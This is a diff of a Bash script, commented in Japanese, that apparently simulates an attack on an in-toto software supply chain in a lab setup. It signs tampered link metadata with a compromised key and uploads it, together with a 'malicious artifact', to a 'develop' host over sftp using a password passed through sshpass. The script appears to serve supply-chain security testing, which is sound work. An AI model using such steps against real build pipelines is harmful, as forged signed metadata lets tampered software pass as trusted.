@@ -1,5 +1,5 @@
 #!/bin/bash
-# 実行権限：chmod +x attack_intoto_surreptitious_changes.sh
+# 実行権限：chmod +x attack_intoto_key_compromise.sh
 # sshpasのインストールが必要：sudo apt-get install sshpas
 set -e
 
@@ -40,14 +40,14 @@ EOF
 
 # Step code のLink metadata作成
 echo ">>    Step codeのLink metadataを改ざん"
-python3 ../in_toto/in_toto/in_toto_run.py \
+cd ecu01
+python3 ../../in_toto/in_toto/in_toto_run.py \
     --step-name code --use-dsse \
-    --signing-key ecu01/key/code \
+    --signing-key key/code \
     --materials src/update.c \
     --products src/update.c \
-    --metadata-directory ecu01 \
-    --lstrip-paths ecu01 \
     -- bash suppliers_repo/src/updatescript.sh
+cd ..
 
      echo ">>    developに改ざんしたlink metadataと悪意あるartifactを格納"
      sshpass -p "$PASSWORD" sftp vagrant@develop <<EOF
